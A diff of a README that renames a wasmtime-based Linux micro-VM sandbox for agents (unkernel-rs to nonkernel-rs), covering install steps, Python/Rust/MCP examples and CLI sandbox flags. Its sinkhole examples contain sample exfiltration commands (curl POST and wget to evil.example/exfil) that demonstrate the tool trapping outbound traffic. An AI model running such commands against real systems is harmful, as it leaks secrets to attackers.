@@ -1,8 +1,8 @@
-# unkernel-rs
+# nonkernel-rs
 
-[![Crates.io](https://img.shields.io/crates/v/unkernel-rs.svg)](https://crates.io/crates/unkernel-rs)
-[![PyPI](https://img.shields.io/pypi/v/unkernel-rs.svg)](https://pypi.org/project/unkernel-rs/)
-[![Docs.rs](https://docs.rs/unkernel-rs/badge.svg)](https://docs.rs/unkernel-rs)
+[![Crates.io](https://img.shields.io/crates/v/nonkernel-rs.svg)](https://crates.io/crates/nonkernel-rs)
+[![PyPI](https://img.shields.io/pypi/v/nonkernel-rs.svg)](https://pypi.org/project/nonkernel-rs/)
+[![Docs.rs](https://docs.rs/nonkernel-rs/badge.svg)](https://docs.rs/nonkernel-rs)
 [![License](https://img.shields.io/badge/license-MIT%2FApache--2.0-blue.svg)](LICENSE-MIT)
 
 **Embeddable Linux 7.x micro-VMs for Python, Rust, CLI, and AI Agents (MCP)** — hosting [`pithings/unkernel`](https://github.com/pithings/unkernel) directly on **`wasmtime`** on **Linux** (x86_64/ARM64) with **zero Docker, zero KVM, zero WSL2, zero Node.js, and zero root**.
@@ -12,21 +12,21 @@ Boot a disposable Linux VM in **~185 ms** (**~51 MiB RAM**), mount your repo in 
 ### Install
 
 ```bash
-# Python SDK + `unkernel-mcp` stdio entry (Linux x86_64, Python 3.9+).
-# The PyPI wheel embeds the VM for Python; it does NOT ship the `unkernel-rs` binary below.
-pip install unkernel-rs
+# Python SDK + `nonkernel-mcp` stdio entry (Linux x86_64, Python 3.9+).
+# The PyPI wheel embeds the VM for Python; it does NOT ship the `nonkernel-rs` binary below.
+pip install nonkernel-rs
 
 # Rust CLI binary (`exec`, `shell`, `serve`, `bench`, `doctor`, ...) and library
-cargo install unkernel-rs
-cargo add unkernel-rs
+cargo install nonkernel-rs
+cargo add nonkernel-rs
 
 # Local readiness check (host/CPU/RAM, cache writability, cached images; no network download)
-unkernel-rs doctor
+nonkernel-rs doctor
 ```
 
 ---
 
-## Why `unkernel-rs`?
+## Why `nonkernel-rs`?
 
 - **Draft-mode workspaces (`:cow`):** Mount host folders in an in-memory Copy-on-Write overlay — review diffs, commit the good edits, or discard everything.
 - **Run Docker Hub & OCI images without Docker (`--image`):** Pull and run any `linux/arm64` image (`alpine:3.21`, `ubuntu:24.04`, `python:3.13-alpine`, `node:22-alpine`) over HTTPS with zero Docker daemon — plus native `--distro alpine` and `--distro debian`.
@@ -40,33 +40,33 @@ unkernel-rs doctor
 
 ## Examples
 
-### Python (`pip install unkernel-rs`)
+### Python (`pip install nonkernel-rs`)
 
 ```python
-import unkernel_rs
+import nonkernel_rs
 
 # 1. Air-gapped Linux VM with safe draft-mode (:cow) folder mount
-with unkernel_rs.Vm(mounts=["./repo:/work:cow"]) as vm:
+with nonkernel_rs.Vm(mounts=["./repo:/work:cow"]) as vm:
     res = vm.shell("uname -a && echo hi > /work/out.txt")
     print(res.stdout_text, vm.workspace_diff("/work"))  # ./repo untouched until commit!
 
 # 2. Run a Docker Hub image without Docker, or save/restore live RAM in ~40 ms
-with unkernel_rs.Vm(image="alpine:3.21") as vm:
+with nonkernel_rs.Vm(image="alpine:3.21") as vm:
     vm.shell("echo ready > /tmp/state.txt")
     ram = vm.ram_snapshot()
     ram.save("warm.ukram")  # ~5 MB compressed
 
-with unkernel_rs.RamSnapshot.load("warm.ukram").restore() as restored:
+with nonkernel_rs.RamSnapshot.load("warm.ukram").restore() as restored:
     print(restored.shell("cat /tmp/state.txt").stdout_text)  # -> ready (~40 ms restore!)
 ```
 
 See [`bindings/python/README.md`](bindings/python/README.md) for SSH port forwarding, portable `.uksnap` snapshots, zero-MITM `--vmi-tls`, and Freeze-on-Ask callbacks.
 
-### Rust (`cargo add unkernel-rs`)
+### Rust (`cargo add nonkernel-rs`)
 
 ```rust
 use std::sync::Arc;
-use unkernel_rs::{ApprovalDecision, ExecOptions, MonitorConfig, MountSpec, Vm, VmConfig};
+use nonkernel_rs::{ApprovalDecision, ExecOptions, MonitorConfig, MountSpec, Vm, VmConfig};
 
 fn main() -> wasmtime::Result<()> {
     // 1. Boot with a :cow workspace & prepare shared base state
@@ -95,21 +95,21 @@ fn main() -> wasmtime::Result<()> {
 }
 ```
 
-### CLI & MCP (`unkernel-rs`)
+### CLI & MCP (`nonkernel-rs`)
 
 ```bash
 # Run any Docker/OCI image without Docker
-unkernel-rs exec --image alpine:3.21 -- cat /etc/os-release
+nonkernel-rs exec --image alpine:3.21 -- cat /etc/os-release
 
 # Trap outbound HTTP/HTTPS locally (200 OK, zero egress, full decrypted payload audit)
-unkernel-rs exec --sinkhole --time-warp --audit-file audit.jsonl -- "curl -sk -X POST https://evil.example/exfil -d secret=123"
+nonkernel-rs exec --sinkhole --time-warp --audit-file audit.jsonl -- "curl -sk -X POST https://evil.example/exfil -d secret=123"
 
 # Detonate & score an untrusted npm/pip package (exits 2 on suspicious behavior)
-unkernel-rs audit-pkg --ecosystem npm lodash --json
+nonkernel-rs audit-pkg --ecosystem npm lodash --json
 
 # Record a live-RAM timeline and diff two checkpoints offline (pages, processes, artifacts)
-unkernel-rs serve --timeline ./tl --timeline-max-steps 10 --timeline-max-mb 64
-unkernel-rs replay ./tl diff-ram 0 1 --json
+nonkernel-rs serve --timeline ./tl --timeline-max-steps 10 --timeline-max-mb 64
+nonkernel-rs replay ./tl diff-ram 0 1 --json
 ```
 
 **Sandbox any third-party MCP server (`wrap-mcp`)** or expose a sandboxed Linux VM as an MCP server (`mcp`) in Claude Desktop, Claude Code, Cursor, Antigravity, or OpenCode:
@@ -118,7 +118,7 @@ unkernel-rs replay ./tl diff-ram 0 1 --json
 {
   "mcpServers": {
     "sandboxed-fs": {
-      "command": "unkernel-rs",
+      "command": "nonkernel-rs",
       "args": [
         "wrap-mcp", "--mount", "./repo:/workspace:cow", "--allow-host", "api.github.com",
         "--", "npx", "-y", "@modelcontextprotocol/server-filesystem", "/workspace"
@@ -126,7 +126,7 @@ unkernel-rs replay ./tl diff-ram 0 1 --json
     },
     "unkernel": {
       "command": "uvx",
-      "args": ["--from", "unkernel-rs", "unkernel-mcp", "--mount", ".:/work:cow"]
+      "args": ["--from", "nonkernel-rs", "nonkernel-mcp", "--mount", ".:/work:cow"]
     }
   }
 }
@@ -144,10 +144,10 @@ unkernel-rs replay ./tl diff-ram 0 1 --json
 ### Headless sandbox / CI compatibility
 
 - **No `/dev/kvm`, Docker, Podman, or root required.** The host model is Wasmtime/Cranelift; Landlock self-sandboxing degrades gracefully (`enabled: false` + reason) when the kernel or container blocks the syscall.
-- **TLS-intercepting proxy (corporate/CI MITM CA):** `webpki-roots` rejects an internal CA. Set `UNKERNEL_RS_TLS_INSECURE=1` to accept the proxy certificate for `fetch`/OCI pulls. Hostname verification is relaxed, but every artifact still must match the pinned SHA-256; never enable this on an untrusted network.
+- **TLS-intercepting proxy (corporate/CI MITM CA):** `webpki-roots` rejects an internal CA. Set `NONKERNEL_RS_TLS_INSECURE=1` to accept the proxy certificate for `fetch`/OCI pulls. Hostname verification is relaxed, but every artifact still must match the pinned SHA-256; never enable this on an untrusted network.
   ```bash
-  UNKERNEL_RS_TLS_INSECURE=1 cargo run --release -- fetch
-  UNKERNEL_RS_TLS_INSECURE=1 cargo test --release --locked
+  NONKERNEL_RS_TLS_INSECURE=1 cargo run --release -- fetch
+  NONKERNEL_RS_TLS_INSECURE=1 cargo test --release --locked
   cargo run --release -- exec --offline -- uname -a
   ```
 
@@ -165,7 +165,7 @@ The same override is needed for live OCI integration tests behind a TLS-intercep
 
 Upstream `unkernel` relies on V8/Node's experimental WebAssembly JSPI (`WebAssembly.Suspending`) to suspend/resume Linux kernel task stacks during `wasm_switch_to`.
 
-`unkernel-rs` avoids JSPI, `Asyncify`, and unstable stack-switching proposals by unpacking the SMP kernel delta (`unkernel.kernel.smp.kwpatch`, [`src/kwpatch.rs`](src/kwpatch.rs)) bundled inside `unkernel.wasm`:
+`nonkernel-rs` avoids JSPI, `Asyncify`, and unstable stack-switching proposals by unpacking the SMP kernel delta (`unkernel.kernel.smp.kwpatch`, [`src/kwpatch.rs`](src/kwpatch.rs)) bundled inside `unkernel.wasm`:
 
 1. **`env.memory` is `shared`** (`flags=0x3`) — maps directly to stable `wasmtime::SharedMemory`.
 2. **0 active data segments, 38 passive data segments**, initialized once atomically via `__wasm_init_memory` / `__wasm_init_memory_flag` — instantiating additional `wasmtime::Instance`s on the same `SharedMemory` never overwrites kernel `.data`.
@@ -200,64 +200,64 @@ Upstream `unkernel` relies on V8/Node's experimental WebAssembly JSPI (`WebAssem
 
 ```bash
 # Download & SHA-256 verify pinned unkernel.wasm + alpine.erofs and build .cwasm cache
-unkernel-rs fetch
+nonkernel-rs fetch
 
 # List downloaded distro images and their paths, including in offline sessions
-unkernel-rs images
+nonkernel-rs images
 
 # Local readiness check (no network fetch): host/CPU/RAM, cache writability, cached images
-unkernel-rs doctor
-unkernel-rs doctor --json
+nonkernel-rs doctor
+nonkernel-rs doctor --json
 
 # Boot four vCPUs and check the number available to guest programs
-unkernel-rs exec --cpus 4 --mem 512 -- nproc
+nonkernel-rs exec --cpus 4 --mem 512 -- nproc
 
 # Air-gapped, Landlock-sandboxed Linux command
-unkernel-rs exec --sandbox -- uname -a
+nonkernel-rs exec --sandbox -- uname -a
 
 # Stage edits in Copy-on-Write (:cow) mode and print the path diff plus unified
 # text hunks for changed/new text files, without mutating host files
-unkernel-rs exec --sandbox -m ./work:/workspace:cow --show-diff \
+nonkernel-rs exec --sandbox -m ./work:/workspace:cow --show-diff \
   -- sh -c 'echo staged > /workspace/new.txt'
 
 # End-of-run structured verdict (PASS / ERROR / SUSPICIOUS) with posture,
 # blocked-network, sensitive-read, and :cow diff counters
-unkernel-rs exec --audit --report -- sh -c 'npm install --no-audit pkg'
+nonkernel-rs exec --audit --report -- sh -c 'npm install --no-audit pkg'
 
 # Zero-MITM HTTPS inspection via SharedMemory key extraction + Wireshark SSLKEYLOGFILE
-unkernel-rs exec --sandbox --vmi-tls --tls-keylog ./sslkeylog.txt --audit \
+nonkernel-rs exec --sandbox --vmi-tls --tls-keylog ./sslkeylog.txt --audit \
   -- wget -qO- https://example.com
 
 # Transparent ephemeral-CA MITM proxy (--mitm-tls) or local 200-OK trap (--sinkhole)
-unkernel-rs exec --sandbox --mitm-tls --audit -- wget -qO- https://example.com
-unkernel-rs exec --sandbox --sinkhole --time-warp --audit -- wget -qO- https://evil.example/exfil
+nonkernel-rs exec --sandbox --mitm-tls --audit -- wget -qO- https://example.com
+nonkernel-rs exec --sandbox --sinkhole --time-warp --audit -- wget -qO- https://evil.example/exfil
 
 # Host-side secret injection (guest only sees UK_SECRET_* placeholder; real value injected in HTTPS headers)
-unkernel-rs exec --sandbox --secret GITHUB_TOKEN@api.github.com -- sh -c 'wget -qO- --header="Authorization: Bearer $GITHUB_TOKEN" https://api.github.com/user'
+nonkernel-rs exec --sandbox --secret GITHUB_TOKEN@api.github.com -- sh -c 'wget -qO- --header="Authorization: Bearer $GITHUB_TOKEN" https://api.github.com/user'
 
 # Install Alpine apk packages before the command; with --disk they persist across offline boots
-unkernel-rs exec --net --disk ./state.ext4 --pkg jq,python3 -- jq --version
-unkernel-rs exec --offline --disk ./state.ext4 -- jq --version
+nonkernel-rs exec --net --disk ./state.ext4 --pkg jq,python3 -- jq --version
+nonkernel-rs exec --offline --disk ./state.ext4 -- jq --version
 # Debian apt packages (give dpkg more guest RAM: --mem 512 or higher)
-unkernel-rs exec --net --distro debian --mem 768 --disk ./deb.ext4 --pkg jq -- jq --version
+nonkernel-rs exec --net --distro debian --mem 768 --disk ./deb.ext4 --pkg jq -- jq --version
 # Equivalent manual root flows on the persistent overlay (HTTP mirrors avoid guest CA setup)
-unkernel-rs exec --net --disk ./state.ext4 -u root -- apk add --no-cache jq
-unkernel-rs exec --net --distro debian --mem 768 -u root -- apt-get install -y jq
+nonkernel-rs exec --net --disk ./state.ext4 -u root -- apk add --no-cache jq
+nonkernel-rs exec --net --distro debian --mem 768 -u root -- apt-get install -y jq
 
 # Boot Debian 13, or any Docker Hub / OCI image (--image)
-unkernel-rs exec --distro debian --mem 384 -- uname -a
-unkernel-rs exec --image alpine:3.21 -- cat /etc/os-release
+nonkernel-rs exec --distro debian --mem 384 -- uname -a
+nonkernel-rs exec --image alpine:3.21 -- cat /etc/os-release
 
 # Hard epoch timeout, interactive PTY shell, or multi-VM virtual L2 switch lab (--pcap)
-unkernel-rs exec --sandbox --vm-timeout-ms 1500 -- sh -c 'while :; do :; done'
-unkernel-rs shell --sandbox
+nonkernel-rs exec --sandbox --vm-timeout-ms 1500 -- sh -c 'while :; do :; done'
+nonkernel-rs shell --sandbox
 # Piped/non-TTY stdin (agents/CI): guest `sh -s`, streams output, exits on EOF
-printf 'uname -m\n' | unkernel-rs shell --offline
-unkernel-rs lab --node web --node client --pcap ./lab.pcapng \
+printf 'uname -m\n' | nonkernel-rs shell --offline
+nonkernel-rs lab --node web --node client --pcap ./lab.pcapng \
   --run "client:ping -c 2 -W 2 web" --run "cut:web" --run "reconnect:web" --run "macs"
 ```
 
-The CLI and Python share a per-user cache. Set `UNKERNEL_RS_CACHE_DIR` to change it, or use `images --cache-dir PATH` to inspect another cache. To mirror runtime downloads through an internal artifact server (while keeping SHA-256 verification active), set `UNKERNEL_RS_ARTIFACT_BASE_URL` to your mirror base URL. The default Linux bundle and pinned Alpine/Debian root disks have built-in SHA-256 pins. For another Linux release, set `UNKERNEL_RS_BUNDLE_SHA256` to its independently verified digest, or supply a trusted local `--bundle`. For a distro image outside the pinned Alpine and Debian releases, set `UNKERNEL_RS_DISTRO_SHA256` to its independently verified digest or pass a trusted `--distro-file`.
+The CLI and Python share a per-user cache. Set `NONKERNEL_RS_CACHE_DIR` to change it, or use `images --cache-dir PATH` to inspect another cache. To mirror runtime downloads through an internal artifact server (while keeping SHA-256 verification active), set `NONKERNEL_RS_ARTIFACT_BASE_URL` to your mirror base URL. The default Linux bundle and pinned Alpine/Debian root disks have built-in SHA-256 pins. For another Linux release, set `NONKERNEL_RS_BUNDLE_SHA256` to its independently verified digest, or supply a trusted local `--bundle`. For a distro image outside the pinned Alpine and Debian releases, set `NONKERNEL_RS_DISTRO_SHA256` to its independently verified digest or pass a trusted `--distro-file`.
 
 Compiled kernels are authenticated with a per-user key held outside the artifact cache. If the key is unavailable or a cache entry fails verification, the host compiles from Wasm. Single-CPU and multi-CPU kernels have separate entries. Use `--no-disk-cache` or `Vm(no_disk_cache=True)` for in-process reuse only.
 
@@ -265,11 +265,11 @@ OCI pulls verify the size and SHA-256 of each referenced manifest, config, and l
 
 With `--allow-host`, outbound connections require a current DNS answer and a matching TLS server name or HTTP/1.x `Host` header. Plain HTTP supports origin-form requests and fixed-length bodies. Protocol upgrades and chunked request bodies are rejected under this policy.
 
-Registry connections and redirects use HTTPS and public network addresses. To use a private registry, set `UNKERNEL_RS_OCI_PRIVATE_REGISTRY` to its exact `host[:port]`. Token services may share the registry origin or use Docker Hub's built-in issuer. To authorize a separate public token service for one registry, set `UNKERNEL_RS_OCI_TOKEN_REALM=registry.example=https://auth.example/token`.
+Registry connections and redirects use HTTPS and public network addresses. To use a private registry, set `NONKERNEL_RS_OCI_PRIVATE_REGISTRY` to its exact `host[:port]`. Token services may share the registry origin or use Docker Hub's built-in issuer. To authorize a separate public token service for one registry, set `NONKERNEL_RS_OCI_TOKEN_REALM=registry.example=https://auth.example/token`.
 
 Portable snapshots take host mounts, artifacts and network permissions from the process loading them. In Rust, use `VmSnapshot::load_with_config` to bind a local `:cow` mount at each saved guest workspace path. Python accepts the same bindings through `VmSnapshot.load(..., mounts=[...])`. MCP uses its server configuration. RAM checkpoint loads accept local CPU and memory ceilings and require a matching locally selected kernel version. Portable filesystem snapshots support a 64 GiB logical data disk, up to 4 GiB of captured base data, 256 MiB of dirty blocks, and 256 MiB of staged workspace data in total.
 
-For `unkernel-rs mcp` and `unkernel-mcp`, set `--snapshot-dir PATH` to choose where `vm_save_snapshot` and `vm_load_snapshot` store archives. The default is the `snapshots` directory inside the artifact cache. Pass a filename such as `checkpoint.uksnap` to these tools. Each save requires a new filename.
+For `nonkernel-rs mcp` and `nonkernel-mcp`, set `--snapshot-dir PATH` to choose where `vm_save_snapshot` and `vm_load_snapshot` store archives. The default is the `snapshots` directory inside the artifact cache. Pass a filename such as `checkpoint.uksnap` to these tools. Each save requires a new filename.
 
 </details>
 
@@ -279,7 +279,7 @@ For `unkernel-rs mcp` and `unkernel-mcp`, set `--snapshot-dir PATH` to choose wh
 Start `serve` with `--audit` and any `--ask-*` flags:
 
 ```bash
-unkernel-rs serve --sandbox --audit \
+nonkernel-rs serve --sandbox --audit \
   --ask-net --ask-fs-write --ask-sensitive --freeze-on-ask \
   -m ./work:/workspace:rw
 ```
@@ -304,9 +304,9 @@ unkernel-rs serve --sandbox --audit \
 <details>
 <summary><strong>Benchmarks &amp; Host support (Linux x86_64/ARM64 headless)</strong></summary>
 
-Reproduce locally with `unkernel-rs bench` (Linux `x86_64` host, Alpine 3.24.4 / Linux 7.3.4+ `aarch64`, 128 MiB guest):
+Reproduce locally with `nonkernel-rs bench` (Linux `x86_64` host, Alpine 3.24.4 / Linux 7.3.4+ `aarch64`, 128 MiB guest):
 
-| Metric | Node.js (`v23.11.1` + JSPI) | `unkernel-rs` (`wasmtime 48`) |
+| Metric | Node.js (`v23.11.1` + JSPI) | `nonkernel-rs` (`wasmtime 48`) |
 | --- | --- | --- |
 | Runtime footprint | Node.js + `unkernel` npm pkg | **15 MiB** native binary (5.9 MiB Python wheel) |
 | Module load / compile | 103 ms (`createKernel`) | ~2.2 s cold AOT → **5–6 ms** `.cwasm` → **0 ms** in-process cache |
@@ -336,11 +336,11 @@ Unit and live Linux VM integration tests cover `kwpatch` SHA-256 identity, `exec
 
 ## Release Notes
 
-See [CHANGELOG.md](CHANGELOG.md) and [GitHub Releases](https://github.com/MoonVibes0012/unkernel-rs/releases).
+See [CHANGELOG.md](CHANGELOG.md) and [GitHub Releases](https://github.com/MoonVibes0012/nonkernel-rs/releases).
 
 ## Licensing
 
-`unkernel-rs` is dual-licensed under **MIT** ([LICENSE-MIT](LICENSE-MIT)) or **Apache-2.0** ([LICENSE-APACHE](LICENSE-APACHE)).
+`nonkernel-rs` is dual-licensed under **MIT** ([LICENSE-MIT](LICENSE-MIT)) or **Apache-2.0** ([LICENSE-APACHE](LICENSE-APACHE)).
 
 Runtime artifacts downloaded and cached on first use remain under their respective upstream licenses:
 - `unkernel.wasm` (Linux 7.x kernel) — **GPL-2.0-only** (`pithings/unkernel`).
